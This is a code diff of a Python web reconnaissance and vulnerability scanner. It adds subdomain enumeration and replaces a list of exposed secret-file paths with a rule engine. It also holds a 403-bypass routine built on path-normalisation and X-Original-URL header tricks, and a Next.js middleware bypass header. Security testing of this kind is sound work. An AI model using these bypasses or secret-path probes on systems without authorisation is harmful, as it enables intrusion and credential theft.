+                src.setdefault(n, "zone wordlist")
+    return {"zone": zone, "names": sorted(found), "sources": src, "wildcard": prof["wildcard"]}
+
+
+def _deep_discovery(domain, names, wildcard_zones=(), crt_ok=True, ct_full=None):
+    """Open the busiest zones (and the zones found inside them, up to KUMO_DEEP_LEVELS)."""
+    max_zones = _env_int("KUMO_DEEP_ZONES", 8, 0, 50)
+    levels = _env_int("KUMO_DEEP_LEVELS", 2, 1, 4)
+    out = {"zones": [], "new": [], "sources": {}}
+    if max_zones <= 0:
+        return out
+    known = set(names)
+    opened = set()
+    frontier = _deep_zones(domain, known, wildcard_zones, limit=max_zones)
+    for level in range(levels):
+        if not frontier or len(opened) >= max_zones:
+            break
+        batch = [z for z in frontier if z["zone"] not in opened][: max_zones - len(opened)]
+        with concurrent.futures.ThreadPoolExecutor(max_workers=4) as ex:
+            results = list(ex.map(lambda z: _expand_zone(z["zone"], domain, crt_ok, ct_full=ct_full), batch))
+        level_new = set()
+        for z, res in zip(batch, results):
+            opened.add(z["zone"])
+            new = [n for n in res["names"] if n not in known]
+            out["zones"].append({**z, "level": level + 1, "found": len(res["names"]), "new": len(new),
+                                 "wildcard": res["wildcard"]})
+            for n in new:
+                known.add(n)
+                level_new.add(n)
+                out["sources"][n] = res["sources"].get(n, "zone wordlist")
+        out["new"] += sorted(level_new)
+        # zones inside what was just found
+        frontier = [z for z in _deep_zones(domain, level_new, (), limit=max_zones, skip=opened)
+                    if "has deep names" in z["reasons"]]
+    return out
+
+
+def _scan_subdomains_raw(domain):
+    """
+    Aggregate subdomains from 8 free passive sources (no API keys needed):
       1. crt.sh   — certificate transparency logs
-      2. HackerTarget — hostsearch API
-      3. RapidDNS — web scrape
-      4. AlienVault OTX — passive DNS
-      5. Shodan InternetDB — hostnames seen on the domain's own IPs
+      2. Cert Spotter, Shodan CT mirror, crt.name — more CT indexes
+      3. HackerTarget — hostsearch API
+      4. RapidDNS — web scrape
+      5. AlienVault OTX — passive DNS
+      6. Shodan InternetDB — hostnames seen on the domain's own IPs
     Then resolve all unique results in parallel.
     """
     subs = set()
@@ -6137,6 +8528,8 @@ def scan_subdomains(domain):
 
     def _add(name, source):
         name = (name or "").strip().lower().rstrip(".").lstrip("*.")
+        if _excluded(name):
+            return False
         if name and name.endswith(f".{domain}") and name != domain:
             subs.add(name)
             attribution.setdefault(name, [])
@@ -6145,18 +8538,33 @@ def scan_subdomains(domain):
             return True
         return False
 
-    # --- Source 1: crt.sh ---
-    try:
-        r = req(f"https://crt.sh/?q=%.{domain}&output=json", timeout=25)
-        if r:
-            for entry in r.json():
-                for name in entry.get("name_value", "").split("\n"):
-                    _add(name, "crt.sh")
-            sources_used.append("crt.sh")
-        else:
-            sources_failed.append("crt.sh")
-    except Exception:
+    # --- Source 1: crt.sh (fetched once per scan, shared with scan_crtsh) ---
+    _crt = _crtsh_entries(domain)
+    _crt_names, _wild_zones = _crtsh_names(_crt, domain)
+    if _crt is not None:
+        for name in _crt_names:
+            _add(name, "crt.sh")
+        sources_used.append("crt.sh")
+    else:
         sources_failed.append("crt.sh")
+
+    # --- More CT indexes (Cert Spotter, Shodan CT mirror, crt.name) ---
+    _wild_zones = set(_wild_zones)
+    _ct_full = set()
+    _ct_counts = {}
+    try:
+        _ct = _ct_sources(domain)
+    except Exception:
+        _ct = {}
+    for _src, _res in _ct.items():
+        if _res["status"] == "ok":
+            _ct_counts[_src] = sum(1 for _n in _res["names"] if _add(_n, _src))
+            _wild_zones |= _res["zones"]
+            sources_used.append(_src)
+            if _res.get("complete"):
+                _ct_full.add(_src)
+        else:
+            sources_failed.append(_src)
 
     # --- Source 2: HackerTarget hostsearch (free tier, no key) ---
     try:
@@ -6217,6 +8625,16 @@ def scan_subdomains(domain):
         sources_failed.append("shodan-internetdb")
     _shodan_new = len(subs) - _shodan_before
 
+    # --- Subdomains of subdomains: open the busiest zones ---
+    try:
+        deep = _deep_discovery(domain, set(subs), _wild_zones, crt_ok=_crt is not None, ct_full=_ct_full)
+    except Exception as _e:
+        deep = {"zones": [], "new": [], "sources": {}, "error": str(_e)}
+    for _n in deep["new"]:
+        _add(_n, "deep:" + deep["sources"].get(_n, "zone wordlist"))
+    if deep["zones"]:
+        sources_used.append("deep-zones")
+
     subs = sorted(subs)
 
     # --- Resolve all found subdomains in parallel ---
@@ -6230,19 +8648,25 @@ def scan_subdomains(domain):
         "ssh", "git", "ci", "cd", "build", "registry", "sentry",
     }
 
+    # Wildcard DNS makes every name "resolve"; those hits are kept in the list
+    # (they came from a real source) but flagged and left out of the counts.
+    wprof = _wildcard_profile(domain)
+
     def resolve_sub(sub):
-        try:
-            r2 = socket.getaddrinfo(sub, None, socket.AF_INET, socket.SOCK_STREAM)
-            ip = r2[0][4][0]
-            prefix = sub.replace(f".{domain}", "").split(".")[-1]
-            is_sensitive = prefix in sensitive_prefixes
-            return {"subdomain": sub, "ip": ip, "alive": True, "sensitive": is_sensitive}
-        except Exception:
-            return {"subdomain": sub, "ip": "-", "alive": False, "sensitive": False}
+        ips = _host_ips(sub)
+        if not ips:
+            return {"subdomain": sub, "ip": "-", "ips": [], "alive": False, "sensitive": False}
+        prefix = sub.replace(f".{domain}", "").split(".")[-1]
+        wc = _wildcard_hit(ips, wprof)
+        return {"subdomain": sub, "ip": ips[0], "ips": ips, "alive": not wc,
+                "wildcard": wc, "sensitive": (prefix in sensitive_prefixes) and not wc}
 
     resolved = []
+    # deep names were found by resolving them, so they always fit under the cap
+    _deep_set = set(deep["new"])
+    _to_resolve = [x for x in subs if x not in _deep_set][:300] + sorted(_deep_set)[:200]
     with concurrent.futures.ThreadPoolExecutor(max_workers=50) as ex:
-        resolved = list(ex.map(resolve_sub, subs[:200]))
+        resolved = list(ex.map(resolve_sub, _to_resolve))
 
     alive = [r for r in resolved if r["alive"]]
     sensitive = [r for r in alive if r["sensitive"]]
@@ -6259,16 +8683,8 @@ def scan_subdomains(domain):
         existing = set(subs)
         ct_only = ct_subs - existing
         if ct_only:
-            def resolve_ct(sub):
-                try:
-                    r2 = socket.getaddrinfo(sub, None, socket.AF_INET, socket.SOCK_STREAM)
-                    ip = r2[0][4][0]
-                    prefix = sub.replace(f".{domain}", "").split(".")[-1]
-                    return {"subdomain": sub, "ip": ip, "alive": True, "sensitive": prefix in sensitive_prefixes}
-                except Exception:
-                    return {"subdomain": sub, "ip": "-", "alive": False, "sensitive": False}
             with concurrent.futures.ThreadPoolExecutor(max_workers=30) as ex:
-                ct_resolved = list(ex.map(resolve_ct, list(ct_only)[:100]))
+                ct_resolved = list(ex.map(resolve_sub, sorted(ct_only)[:100]))
             resolved.extend(ct_resolved)
             alive = [r for r in resolved if r["alive"]]
             sensitive = [r for r in alive if r["sensitive"]]
@@ -6277,7 +8693,19 @@ def scan_subdomains(domain):
     except Exception:
         pass
 
+    # ── Live check: what each alive name actually serves ──
+    # Sensitive names first, so the cap never drops the interesting ones.
+    _probe_cap = _env_int("KUMO_PROBE_MAX", 80, 0)
+    _order = sorted(alive, key=lambda r: (not r["sensitive"], r["subdomain"]))[:_probe_cap]
+    with concurrent.futures.ThreadPoolExecutor(max_workers=20) as ex:
+        for row, pr in zip(_order, ex.map(lambda r: _http_probe(r["subdomain"], timeout=5), _order)):
+            row["http"] = {k: pr[k] for k in ("status", "title", "server", "url", "platforms")}
+    live_http = [r for r in alive if (r.get("http") or {}).get("status")]
+
     return {
+        "wildcard_detected": wprof["wildcard"],
+        "wildcard_ips": sorted(wprof["ips"]),
+        "live_http": len(live_http),
         "total":         len(subs),
         "alive_count":   len(alive),
         "subdomains":    subs,
@@ -6294,7 +8722,15 @@ def scan_subdomains(domain):
             src: sum(1 for srcs in attribution.values() if src in srcs)
             for src in sorted({s for srcs in attribution.values() for s in srcs})
         },
+        # Names that only one source knew: what each source really adds.
+        "source_unique": {
+            src: sum(1 for srcs in attribution.values() if srcs == [src])
+            for src in sorted({s for srcs in attribution.values() for s in srcs})
+        },
         "shodan_new":    _shodan_new,
+        "deep_zones":    deep["zones"],
+        "deep_new":      len(deep["new"]),
+        "wildcard_cert_zones": sorted(_wild_zones),
     }
 
 
@@ -6313,9 +8749,13 @@ def scan_whatweb(domain):
     whatweb_bin = shutil.which("whatweb")
     if whatweb_bin:
         try:
+            cmd = [whatweb_bin, "--color=never", "--no-errors", "-a", "3"]
+            if http_profile(domain):
+                cmd += ["--user-agent", profile_user_agent(domain)]
+                for name, value in profile_headers(domain).items():
+                    cmd += ["--header", f"{name}:{value}"]
             result = subprocess.run(
-                [whatweb_bin, "--color=never", "--no-errors", "-a", "3",
-                 f"https://{domain}"],
+                cmd + [f"https://{domain}"],
                 capture_output=True, text=True, timeout=30
             )
             output = result.stdout.strip() or result.stderr.strip()
@@ -6373,7 +8813,10 @@ _WW_CMS_SIGS = {
     "Webflow":            [r'assets[\-.]website\.files\.com', r'uploads-ssl\.webflow\.com',
                            r'\.webflow\.io',
                            ("b", r'name=["\']generator["\'][^>]*Webflow')],
-    "Magento":            [r'Mage\.Cookies', r'/skin/frontend/', r'var BLANK_URL'],
+    "Magento":            [r'Mage\.Cookies', r'/skin/frontend/', r'var BLANK_URL',
+                           r'/static/version\d{6,}/frontend/', r'data-mage-init=',
+                           ("h", r'X-Magento-(?:Cache|Tags|Vary)'),
+                           ("h", r'mage-cache-sessid')],
     # The 1.6-era signature (blockcart + `var prestashop`) misses every modern
     # shop, so the deep scan found PrestaShop while the fingerprint table said
     # nothing and the two disagreed. All structural: native modules are named
@@ -6402,7 +8845,7 @@ _WW_ECOM_SIGS = {
 # The platforms scan_cms can actually go deep on. Anything else that is
 # fingerprinted gets reported as identified-but-not-deep-scanned, so a
 # Magento site is never mistaken for a site with nothing to check.
-_CMS_DEEP_SCANNED = {"WordPress", "Joomla", "Drupal", "PrestaShop"}
+_CMS_DEEP_SCANNED = {"WordPress", "Joomla", "Drupal", "PrestaShop", "Magento"}
 
 
 # The full whatweb signature table, at module level so the browser-extension
@@ -6718,1252 +9161,241 @@ def scan_nuclei(domain):
     return result
 
 
+def _raw_get(url, headers=None, timeout=6):
+    """GET a URL exactly as written: requests/urllib3 would normalise '/./' and '%2e'."""
+    s = requests.Session()
+    try:
+        prep = requests.Request("GET", url.split("?")[0].rsplit("/", 1)[0] + "/x",
+                                headers=headers or {}).prepare()
+        prep.url = url
+        return s.send(prep, timeout=timeout, verify=False, allow_redirects=False)
+    finally:
+        s.close()
+
+
+def _bypass_variants(path):
+    """Path and header forms that front-end access rules often match differently from the backend."""
+    p = path.rstrip("/") or "/"
+    trail = "/" if path.endswith("/") and p != "/" else ""
+    out = [
+        (f"/%2e{p}{trail}", None, "%2e prefix"),
+        (f"/.{p}{trail}", None, "/./ prefix"),
+        (f"{p}/.{trail}" if not trail else f"{p}/./", None, "trailing /."),
+        (f"{p};/", None, "; path parameter"),
+        (f"{p}..;/", None, "..; (Tomcat/Spring)"),
+        (f"{p}%20{trail}", None, "trailing %20"),
+        (f"{p}%09{trail}", None, "trailing %09"),
+    ]
+    if p.upper() != p:
+        out.append((p.upper() + trail, None, "upper case"))
+    out.append(("/", {"X-Original-URL": path}, "X-Original-URL header"))
+    out.append(("/", {"X-Rewrite-URL": path}, "X-Rewrite-URL header"))
+    return out
+
+
+def _try_403_bypass(base, path, home_fp=None, validate=None):
+    """
+    A path answered 401/403: do common normalisation tricks reach it anyway?
+
+    A variant counts only if it answers 200, carries the content the path is
+    supposed to hold (validate), and the same trick on a random path that
+    cannot exist does NOT also answer 200 (a host that answers every odd URL
+    with its homepage would otherwise "bypass" everything).
+    """
+    import random as _rnd, string as _s
+    ua = {"User-Agent": DEFAULT_UA}
+    rnd_path = "/" + "".join(_rnd.choices(_s.ascii_lowercase, k=12)) + ("/" if path.endswith("/") else "")
+    for (vp, vh, label), (cp, ch, _l) in zip(_bypass_variants(path), _bypass_variants(rnd_path)):
+        try:
+            r = _raw_get(base + vp, {**ua, **(vh or {})})
+        except Exception:
+            continue
+        if r.status_code != 200 or len(r.content or b"") < 20 or _looks_soft_404(r):
+            continue
+        if validate and not validate(r):
+            continue
+        try:
+            c = _raw_get(base + cp, {**ua, **(ch or {})})
+            if c.status_code == 200 and abs(len(c.content) - len(r.content)) <= max(64, len(r.content) * 0.05):
+                continue          # the trick returns this for anything: not a bypass
+        except Exception:
+            pass
+        return {"variant": vp, "headers": vh, "technique": label, "status": 200,
+                "size": len(r.content), "url": base + vp}
+    return None
+
+
 def _nuclei_manual_checks(domain):
     """
-    Lightweight manual exposure checks run when nuclei is not installed.
-    Checks 100+ paths inspired by top Nuclei templates:
-    exposures, misconfigs, WordPress, admin panels, CVE-based paths, etc.
+    The vulnerability scanner: every check is a rule now (playbook, exposure
+    list, templates, recent CVEs), run once by _run_vuln_rules with one set of
+    false-positive guards. Two checks that need several dependent requests
+    stay as code (_nuclei_code_checks).
     """
     if not HAS_REQUESTS:
         return {"error": "requests required", "findings": []}
 
-    EXPOSURE_PATHS = [
-        # ── Environment & Secrets (nuclei: exposures/files) ──
-        ("/.env",                         "Environment File Exposed",             "critical"),
-        ("/.env.local",                   ".env.local Exposed",                   "critical"),
-        ("/.env.production",              ".env.production Exposed",              "critical"),
-        ("/.env.backup",                  ".env Backup Exposed",                  "critical"),
-        ("/.env.dev",                     ".env.dev Exposed",                     "critical"),
-        ("/.env.staging",                 ".env.staging Exposed",                 "critical"),
-        ("/.env.example",                 ".env.example Exposed",                 "medium"),
-        ("/config.env",                   "config.env Exposed",                   "critical"),
-        ("/.npmrc",                       ".npmrc (npm credentials) Exposed",     "high"),
-        ("/.pyc",                         "Python compiled file Exposed",         "medium"),
-        ("/config.yaml",                  "config.yaml Exposed",                  "high"),
-        ("/config.yml",                   "config.yml Exposed",                   "high"),
-        ("/application.properties",       "Spring Properties Exposed",            "high"),
-        ("/application.yml",              "Spring YAML Config Exposed",           "high"),
-        ("/settings.py",                  "Django Settings Exposed",              "high"),
-        ("/local_settings.py",            "Django Local Settings Exposed",        "critical"),
-        ("/secrets.yaml",                 "Secrets YAML Exposed",                 "critical"),
-        ("/credentials.json",             "Credentials JSON Exposed",             "critical"),
-        ("/service-account.json",         "GCP Service Account Key Exposed",      "critical"),
-        ("/firebase.json",                "Firebase Config Exposed",              "high"),
-        ("/.firebase",                    ".firebase Config Exposed",             "high"),
-        # ── Git / Source Control (nuclei: exposures/git) ──
-        ("/.git/config",                  ".git Config Exposed",                  "critical"),
-        ("/.git/HEAD",                    ".git HEAD Exposed",                    "critical"),
-        ("/.git/COMMIT_EDITMSG",          ".git Commit Message Exposed",          "high"),
-        ("/.git/index",                   ".git Index Exposed",                   "high"),
-        ("/.git/logs/HEAD",               ".git Log Exposed",                     "high"),
-        ("/.gitignore",                   ".gitignore Exposed",                   "low"),
-        ("/.svn/entries",                 "SVN Entries Exposed",                  "high"),
-        ("/.svn/wc.db",                   "SVN Database Exposed",                 "high"),
-        ("/.hg/hgrc",                     "Mercurial Config Exposed",             "high"),
-        # ── Database Backups (nuclei: exposures/backups) ──
-        ("/backup.sql",                   "SQL Backup Exposed",                   "critical"),
-        ("/dump.sql",                     "SQL Dump Exposed",                     "critical"),
-        ("/database.sql",                 "Database SQL Exposed",                 "critical"),
-        ("/db.sql",                       "DB SQL Backup Exposed",                "critical"),
-        ("/backup.zip",                   "Backup ZIP Exposed",                   "critical"),
-        ("/backup.tar.gz",                "Backup TAR Exposed",                   "critical"),
-        ("/site.tar.gz",                  "Site Archive Exposed",                 "critical"),
-        ("/www.tar.gz",                   "www Archive Exposed",                  "critical"),
-        ("/db.sqlite",                    "SQLite Database Exposed",              "critical"),
-        ("/db.sqlite3",                   "SQLite3 Database Exposed",             "critical"),
-        ("/data.db",                      "Data Database Exposed",                "critical"),
-        # ── WordPress (nuclei: http/cms/wordpress) ──
-        ("/wp-admin/",                    "WordPress Admin Panel",                "medium"),
-        ("/wp-login.php",                 "WordPress Login Page",                 "low"),
-        ("/wp-config.php.bak",            "WP Config Backup Exposed",             "critical"),
-        ("/wp-config.php~",               "WP Config Backup (~) Exposed",         "critical"),
-        ("/wp-config.php.orig",           "WP Config Orig Exposed",               "critical"),
-        ("/wp-content/debug.log",         "WordPress Debug Log Exposed",          "high"),
-        ("/wp-content/uploads/",          "WordPress Uploads Accessible",         "medium"),
-        ("/wp-json/wp/v2/users",          "WordPress Users API (REST)",           "medium"),
-        ("/wp-json/wp/v2/posts",          "WordPress Posts API (REST)",           "info"),
-        ("/xmlrpc.php",                   "WordPress XMLRPC Enabled",             "medium"),
-        ("/wp-cron.php",                  "WordPress Cron Exposed",               "low"),
-        ("/readme.html",                  "WordPress Readme (version leak)",      "info"),
-        ("/license.txt",                  "WordPress License (version leak)",     "info"),
-        ("/wp-includes/version.php",      "WordPress Version File Exposed",       "medium"),
-        # ── Admin & Control Panels ──
-        ("/admin/",                       "Admin Panel",                          "medium"),
-        ("/administrator/",               "Administrator Panel",                  "medium"),
-        ("/admin/login",                  "Admin Login Page",                     "medium"),
-        ("/phpmyadmin/",                  "phpMyAdmin Exposed",                   "critical"),
-        ("/pma/",                         "phpMyAdmin (pma) Exposed",             "critical"),
-        ("/phpmyadmin/index.php",         "phpMyAdmin Index",                     "critical"),
-        ("/adminer.php",                  "Adminer DB Tool Exposed",              "critical"),
-        ("/adminer/",                     "Adminer Directory Exposed",            "critical"),
-        ("/manager/html",                 "Tomcat Manager Exposed",               "critical"),
-        ("/manager/status",               "Tomcat Status Exposed",                "high"),
-        ("/jenkins/",                     "Jenkins CI Exposed",                   "high"),
-        ("/jenkins/login",                "Jenkins Login",                        "high"),
-        ("/grafana/login",                "Grafana Login",                        "high"),
-        ("/kibana/",                      "Kibana Dashboard Exposed",             "high"),
-        ("/solr/",                        "Apache Solr Admin Exposed",            "high"),
-        ("/console",                      "Console Exposed",                      "high"),
-        ("/cpanel/",                      "cPanel Exposed",                       "high"),
-        ("/webmin/",                      "Webmin Exposed",                       "critical"),
-        ("/_profiler/",                   "Symfony Profiler Exposed",             "high"),
-        # ── Debug & Information Disclosure ──
-        ("/phpinfo.php",                  "phpinfo() Exposed",                    "high"),
-        ("/info.php",                     "phpinfo (info.php) Exposed",           "high"),
-        ("/test.php",                     "test.php Exposed",                     "medium"),
-        ("/server-status",                "Apache server-status Exposed",         "medium"),
-        ("/server-info",                  "Apache server-info Exposed",           "medium"),
-        ("/trace",                        "HTTP TRACE Enabled",                   "medium"),
-        ("/debug",                        "Debug Endpoint Exposed",               "high"),
-        ("/debug/vars",                   "Go debug/vars Exposed",                "high"),
-        ("/debug/pprof",                  "Go pprof Exposed",                     "high"),
-        ("/error_log",                    "Error Log Exposed",                    "high"),
-        ("/logs/error.log",               "Error Log File Exposed",               "high"),
-        ("/log/error.log",                "Error Log Exposed",                    "high"),
-        ("/storage/logs/laravel.log",     "Laravel Log Exposed",                  "high"),
-        ("/_/metrics",                    "Metrics Endpoint Exposed",             "medium"),
-        # ── Spring Boot Actuator (nuclei: misconfigs/springboot) ──
-        ("/actuator",                     "Spring Actuator Root Exposed",         "high"),
-        ("/actuator/env",                 "Spring Actuator /env (secrets!)",      "critical"),
-        ("/actuator/health",              "Spring Actuator /health",              "medium"),
-        ("/actuator/metrics",             "Spring Actuator /metrics",             "medium"),
-        ("/actuator/mappings",            "Spring Actuator /mappings",            "medium"),
-        ("/actuator/beans",               "Spring Actuator /beans",               "medium"),
-        ("/actuator/dump",                "Spring Actuator /dump",                "high"),
-        ("/actuator/trace",               "Spring Actuator /trace",               "high"),
-        ("/actuator/shutdown",            "Spring Actuator /shutdown (!)",        "critical"),
-        # ── API & Documentation ──
-        ("/graphql",                      "GraphQL Endpoint",                     "medium"),
-        ("/graphiql",                     "GraphiQL IDE Exposed",                 "high"),
-        ("/playground",                   "GraphQL Playground Exposed",           "high"),
-        ("/swagger-ui.html",              "Swagger UI Exposed",                   "medium"),
-        ("/swagger-ui/",                  "Swagger UI (alt) Exposed",             "medium"),
-        ("/swagger.json",                 "Swagger JSON Exposed",                 "medium"),
-        ("/swagger.yaml",                 "Swagger YAML Exposed",                 "medium"),
-        ("/api-docs",                     "OpenAPI Docs Exposed",                 "medium"),
-        ("/api-docs.json",                "OpenAPI JSON Exposed",                 "medium"),
-        ("/openapi.json",                 "OpenAPI Spec Exposed",                 "medium"),
-        ("/openapi.yaml",                 "OpenAPI YAML Exposed",                 "medium"),
-        ("/.well-known/openid-configuration", "OIDC Config Exposed",             "low"),
-        ("/.well-known/jwks.json",        "JWKS (JWT Keys) Exposed",              "medium"),
-        # ── Cloud & Infrastructure ──
-        ("/docker-compose.yml",           "Docker Compose File Exposed",          "high"),
-        ("/docker-compose.yaml",          "Docker Compose YAML Exposed",          "high"),
-        ("/Dockerfile",                   "Dockerfile Exposed",                   "medium"),
-        ("/.dockerenv",                   "Docker Environment File",              "medium"),
-        ("/kubernetes.yml",               "Kubernetes Config Exposed",            "high"),
-        ("/.kube/config",                 "Kubernetes Config File Exposed",       "critical"),
-        ("/terraform.tfvars",             "Terraform Vars Exposed",               "critical"),
-        ("/terraform.tfstate",            "Terraform State Exposed",              "critical"),
-        ("/ansible.cfg",                  "Ansible Config Exposed",               "high"),
-        # ── Sensitive Files & Configs ──
-        ("/.htpasswd",                    ".htpasswd Credentials Exposed",        "critical"),
-        ("/.htaccess",                    ".htaccess Exposed",                    "medium"),
-        ("/web.config",                   "IIS web.config Exposed",               "high"),
-        ("/WEB-INF/web.xml",              "Java WEB-INF/web.xml Exposed",         "critical"),
-        ("/WEB-INF/classes/",             "Java Classes Directory Exposed",       "critical"),
-        ("/.DS_Store",                    ".DS_Store (macOS) Exposed",            "medium"),
-        ("/Thumbs.db",                    "Thumbs.db Exposed",                    "low"),
-        ("/crossdomain.xml",              "crossdomain.xml Present",              "low"),
-        ("/clientaccesspolicy.xml",       "Silverlight Policy Exposed",           "low"),
-        ("/package.json",                 "package.json Exposed",                 "medium"),
-        ("/composer.json",                "composer.json Exposed",                "low"),
-        ("/Gemfile",                      "Gemfile Exposed",                      "low"),
-        ("/requirements.txt",             "requirements.txt Exposed",             "low"),
-        # ── Security & Disclosure ──
-        ("/.well-known/security.txt",     "security.txt Present",                 "info"),
-        ("/security.txt",                 "security.txt (alt) Present",           "info"),
-        ("/robots.txt",                   "robots.txt Present",                   "info"),
-        ("/sitemap.xml",                  "sitemap.xml Present",                  "info"),
-        # ── CI/CD & DevOps ──
-        ("/.travis.yml",                  "Travis CI Config Exposed",             "medium"),
-        ("/.circleci/config.yml",         "CircleCI Config Exposed",              "medium"),
-        ("/.github/workflows/",           "GitHub Actions Workflows",             "low"),
-        ("/Jenkinsfile",                  "Jenkinsfile Exposed",                  "medium"),
-        ("/.gitlab-ci.yml",               "GitLab CI Config Exposed",             "medium"),
-        # ── Takeover / Orphaned ──
-        ("/humans.txt",                   "humans.txt Present",                   "info"),
-        ("/CHANGELOG.md",                 "Changelog Exposed (version leak)",     "info"),
-        ("/README.md",                    "README Exposed",                       "info"),
-        ("/INSTALL.md",                   "Install Guide Exposed",                "low"),
-    ]
-
-    findings = []
-
-    # Fingerprint catch-all / WAF so we don't flag the generic 403/404 page
-    # that many hosts return for every path.
     base_sigs = _catchall_baseline(domain)
-
-    # Learn the site's own brand from the homepage title. Sites with catch-all
-    # routing answer /phpmyadmin/ with their OWN page titled "phpMyAdmin · Site"
-    # — that is the site echoing the path, not an exposed product.
+    # The site's own brand, from the homepage title. Sites with catch-all
+    # routing answer /phpmyadmin/ with their OWN page titled "phpMyAdmin · Site":
+    # that is the site echoing the path, not an exposed product.
     _brand = None
     try:
-        _hp = requests.get(f"https://{domain}", timeout=8, verify=False,
-                           allow_redirects=True,
-                           headers={"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36"})
+        _hp = requests.get(f"https://{domain}", timeout=8, verify=False, allow_redirects=True,
+                           headers={"User-Agent": DEFAULT_UA})
         _brand = _site_brand(domain, _hp)
     except Exception:
         _brand = _site_brand(domain)
 
-    def check_path(item):
-        path, name, severity = item
-        for scheme in ["https", "http"]:
-            try:
-                r = requests.get(
-                    f"{scheme}://{domain}{path}",
-                    timeout=6,
-                    allow_redirects=False,
-                    headers={"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36"},
-                    verify=False,
-                )
-                # Suppress catch-all / WAF responses (same as a random path)
-                if _is_catchall(r, base_sigs) or _looks_soft_404(r):
-                    return None
-
-                if r.status_code == 200:
-                    if len(r.content) < 50:
-                        return None
-                    # An HTML page from the target's own site that merely echoes
-                    # the requested path is not an exposed asset.
-                    if _looks_like_html(r.content) and (
-                            _echoes_path(r, path) or _is_site_own_page(r, _brand)):
-                        return None
-                    content = r.text[:500].lower()
-                    # Admin panels: require a real login page, not a homepage
-                    if path in ("/admin/", "/wp-admin/"):
-                        if not any(k in content for k in ("login", "password", "admin", "sign in")):
-                            return None
-                    # Raw sensitive files: require the actual file content
-                    if not _rawfile_validated(path, r.content):
-                        return None
-                    return {
-                        "path": path, "name": name, "severity": severity,
-                        "status": r.status_code, "size": len(r.content),
-                        "body_fp": _body_fp(r, path),
-                        "url": f"{scheme}://{domain}{path}",
-                        "description": f"HTTP 200 — {len(r.content)} bytes",
-                    }
-                elif r.status_code in (401, 403):
-                    # Path is blocked, NOT exposed. This is weak signal — report as
-                    # low/info only, and never as the original critical severity.
-                    demoted = "info" if severity in ("critical", "high") else "low"
-                    return {
-                        "path": path, "name": name + " (access forbidden — path may exist)",
-                        "severity": demoted, "status": r.status_code, "size": len(r.content),
-                        "body_fp": _body_fp(r, path),
-                        "url": f"{scheme}://{domain}{path}",
-                        "description": f"HTTP {r.status_code} — access blocked (not confirmed exposed)",
-                    }
-                elif r.status_code == 500:
-                    return {
-                        "path": path, "name": name + " (server error)",
-                        "severity": "low", "status": 500, "size": len(r.content),
-                        "url": f"{scheme}://{domain}{path}",
-                        "description": "HTTP 500 — server error triggered",
-                    }
-                # 301/302/307/308 and everything else → ignore (redirects are noise)
-                break
-            except Exception:
-                break
-        return None
-
-    import requests as req_lib
+    # 403-bypass attempts cost ~20 requests each: at most this many per scan,
+    # spent on blocked critical/high exposure paths.
+    budget = [_env_int("KUMO_BYPASS_MAX", 15, 0)]
+    stats = {}
     try:
-        import urllib3
-        urllib3.disable_warnings()
+        found = _run_vuln_rules(domain, base_sigs, brand=_brand, stats=stats, bypass_budget=budget)
     except Exception:
-        pass
+        found = []
 
-    with concurrent.futures.ThreadPoolExecutor(max_workers=15) as ex:
-        results = list(ex.map(check_path, EXPOSURE_PATHS))
+    exposure = [f for f in found if f.get("source") == "exposure_list"]
+    rest = [f for f in found if f.get("source") != "exposure_list"]
+    # a host answering many paths with the same blocked/odd page is one fact, not many
+    exposure = _drop_uniform_findings(exposure)
+    # a validated playbook rule beats the plain path-list hit on the same path
+    playbook_paths = {f.get("path") for f in rest if f.get("source") == "rule_playbook"}
+    exposure = [f for f in exposure if f.get("path") not in playbook_paths]
 
-    severity_order = {"critical": 0, "high": 1, "medium": 2, "low": 3, "info": 4}
-    findings = sorted(
-        [r for r in results if r is not None],
-        key=lambda x: severity_order.get(x["severity"], 99)
-    )
-    findings = _drop_uniform_findings(findings)
+    try:
+        code = _nuclei_code_checks(domain, base_sigs)
+    except Exception:
+        code = []
 
+    findings = exposure + rest + code
+    order = {"critical": 0, "high": 1, "medium": 2, "low": 3, "info": 4}
+    findings.sort(key=lambda x: order.get(x.get("severity", "info"), 5))
     counts = {}
     for f in findings:
-        sev = f["severity"]
-        counts[sev] = counts.get(sev, 0) + 1
-
-    # ── Version Detection + CVE-based exploit templates ──
-    # These do content-matching like real Nuclei templates
-    exploit_findings = _nuclei_exploit_templates(domain)
-    for ef in exploit_findings:
-        findings.append(ef)
-        s = ef.get("severity", "info")
-        counts[s] = counts.get(s, 0) + 1
-
-    # ── Recent-CVE detection templates (2024-2026) ──
-    # Detection-only: fingerprints product exposure / version, no exploitation.
-    recent_findings = _nuclei_recent_cve_checks(domain)
-    for rf in recent_findings:
-        findings.append(rf)
-        s = rf.get("severity", "info")
-        counts[s] = counts.get(s, 0) + 1
-
-    # ── Rule playbook (nuclei-style matchers) ──
-    # Each rule requires product identification AND vulnerability evidence, so
-    # these are the highest-confidence findings in the report.
-    try:
-        rule_sigs = _catchall_baseline(domain)
-        rule_findings = _run_vuln_rules(domain, rule_sigs, brand=_brand)
-    except Exception:
-        rule_findings = []
-    # Prefer a validated rule hit over a generic path-list hit for the same path
-    rule_paths = {f.get("path") for f in rule_findings}
-    if rule_paths:
-        removed = [f for f in findings if f.get("path") in rule_paths]
-        for f in removed:
-            s = f.get("severity", "info")
-            counts[s] = max(0, counts.get(s, 0) - 1)
-        findings = [f for f in findings if f.get("path") not in rule_paths]
-    for rf in rule_findings:
-        findings.append(rf)
-        s = rf.get("severity", "info")
-        counts[s] = counts.get(s, 0) + 1
-
-    findings.sort(key=lambda x: {"critical":0,"high":1,"medium":2,"low":3,"info":4}.get(x.get("severity","info"),5))
+        counts[f.get("severity", "info")] = counts.get(f.get("severity", "info"), 0) + 1
 
     return {
         "total": len(findings),
         "severity_counts": counts,
         "findings": findings,
-        "rules_run": len(VULN_RULES) + len(VULN_RULES_EXTENDED),
+        "rules_run": stats.get("rules", len(_all_vuln_rules())),
+        "rule_requests": stats.get("requests"),
+        "code_checks": len(_NUCLEI_CODE_CHECKS),
+        "exposure_paths": len(EXPOSURE_PATHS),
         "source": "manual_checks",
     }
 
 
-def _nuclei_recent_cve_checks(domain):
+_NEXT_MW_HEADERS = (
+    "middleware:middleware:middleware:middleware:middleware",                 # 15.x (recursion limit)
